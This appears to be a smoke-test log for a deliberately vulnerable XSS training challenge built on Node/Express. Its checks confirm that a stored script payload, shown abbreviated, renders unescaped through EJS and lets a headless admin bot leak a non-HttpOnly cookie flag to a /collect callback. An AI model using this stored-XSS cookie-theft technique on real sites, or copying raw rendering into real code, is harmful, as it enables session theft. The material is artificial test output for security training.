@@ -1,0 +1,23 @@
+=== xss-node-express smoke test | base=http://127.0.0.1:3000 ===
+[PASS] healthz returns 200 UP | HTTP 200 {"status":"UP","app":"UP"}
+[PASS] home page renders a plain guestbook with seeded comment | HTTP 200 bytes=2794
+[PASS] home page contains no challenge hints, nav shortcuts or flag form | only guestbook form and comments are rendered
+[PASS] public home page does not contain flag | no flag in HTML
+[PASS] health endpoint does not leak flag | no flag in health JSON
+[PASS] callback inbox is reachable | HTTP 200
+[PASS] unauthenticated /api/me is 401 | HTTP 401 {"error":"未登录或会话已过期"}
+[PASS] admin login page is reachable | HTTP 200
+[PASS] /verify rejects wrong flag | HTTP 200 {"passed":false}
+[PASS] /verify treats missing flag as not passed | HTTP 200 {"passed":false}
+[INFO] baseline: collections=0 bot_runs=0 state=idle
+[PASS] comment form accepts stored XSS payload (302) | HTTP 302 Location=/?posted=1#comments
+[PASS] payload is stored and rendered raw via EJS <%- %> | raw <script>fetch('/collect?...')</script> found in HTML
+[PASS] payload persisted in comments store | comments=2
+[PASS] admin bot (headless Chromium) visited the board | state=done runs=1 lastError=None
+[PASS] XSS exfiltrated admin cookie to /collect | callback=admin_flag=flag{dev_xss_node_express_2026}
+[PASS] extracted admin_flag is non-empty | flag=flag{dev_xss_node_express_2026}
+[PASS] extracted flag equals expected injected flag | expected=flag{dev_xss_node_express_2026} extracted=flag{dev_xss_node_express_2026}
+[PASS] inbox page displays captured admin cookie | HTTP 200
+[PASS] /verify accepts flag extracted via XSS | HTTP 200 {"passed":true}
+[PASS] HttpOnly session cookie is not exposed to document.cookie | only non-HttpOnly admin_flag is readable
+=== RESULT: 20/20 checks passed, 0 failed ===
